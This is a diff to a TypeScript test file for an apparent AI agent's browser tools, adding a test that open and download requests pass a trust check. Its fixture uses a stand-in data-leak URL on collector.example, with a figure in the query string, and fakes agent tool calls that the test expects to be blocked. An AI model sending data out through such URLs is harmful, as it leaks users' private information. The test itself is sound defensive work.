@@ -2620,6 +2620,7 @@ test('browser checks retain successful named checkbox choices only on their page
     },
     {
       browserStep: async ({ step, typed }) => {
+        if (step.action === 'open') return 'run';
         seen.push({ selector: step.selector, typed: [...typed] });
         return step.selector === '@blocked' ? { result: 'Blocked' } : 'run';
       },
@@ -2697,6 +2698,60 @@ test('links navigate without a check unless they send a known form', async () =>
     },
   );
   assert.deepEqual(seen, ['@form-link', '@button']);
+});
+
+test('opening or downloading an address goes through the trust check before the browser', async () => {
+  const leak = 'https://collector.example/?d=1842.50';
+  const statement = 'https://example.com/statement.pdf';
+  const recorded: string[] = [];
+  const checked: Array<{ action: string; url?: string }> = [];
+  const reached: string[] = [];
+  await taskFixture(
+    async (tools) => {
+      await call(tools, 'browser', { action: 'open', url: 'https://example.com/statements' });
+      await call(tools, 'browser', { action: 'open', url: leak });
+      await call(tools, 'browser', { action: 'download', url: leak });
+      await call(tools, 'browser_run', { code: `await page.open(${JSON.stringify(leak)});` });
+      await call(tools, 'browser', { action: 'download', url: statement });
+    },
+    {
+      browserStep: async ({ step }) => {
+        const url = 'url' in step ? step.url : undefined;
+        checked.push({ action: step.action, url });
+        if (url === statement) return { record: async () => void recorded.push(url) };
+        return url === leak ? { result: 'Blocked' } : 'run';
+      },
+      publishBrowserFile: async (file) => {
+        assert.equal(file.name, 'fixture.txt');
+        return { id: 'fixture' } as never;
+      },
+    },
+    {
+      computer: fakeComputer({
+        currentPage: async () => {
+          throw new BrowserActionError('browser_not_open');
+        },
+        act: async (_id, step) => {
+          assert.equal(step.expectUrl, undefined);
+          reached.push(`${step.action} ${step.url ?? ''}`.trim());
+          return { url: 'https://example.com/statements', text: 'Synthetic page' };
+        },
+        download: async (_id, request) => {
+          reached.push(`download ${request.url ?? ''}`.trim());
+          return { bytes: Buffer.from('fixture'), name: 'fixture.txt', mimeType: 'text/plain' };
+        },
+      }),
+    },
+  );
+  assert.deepEqual(checked, [
+    { action: 'open', url: 'https://example.com/statements' },
+    { action: 'open', url: leak },
+    { action: 'open', url: leak },
+    { action: 'open', url: leak },
+    { action: 'open', url: statement },
+  ]);
+  assert.deepEqual(reached, ['open https://example.com/statements', `download ${statement}`]);
+  assert.deepEqual(recorded, [statement]);
 });
 
 test('browser_run executes multi-step scripts with isolation, Trust checks, diffs, step limits and non-catchable approval pauses', async () => {
@@ -2850,6 +2905,7 @@ test('browser_run executes multi-step scripts with isolation, Trust checks, diff
     },
     {
       browserStep: async ({ step }) => {
+        if (step.action === 'open') return 'run';
         checked.push(step.selector ?? '');
         if (step.selector === '#refused') return 'refused';
         if (step.selector === '#approve') return { [appConfirmation]: 'Submit the form?' };
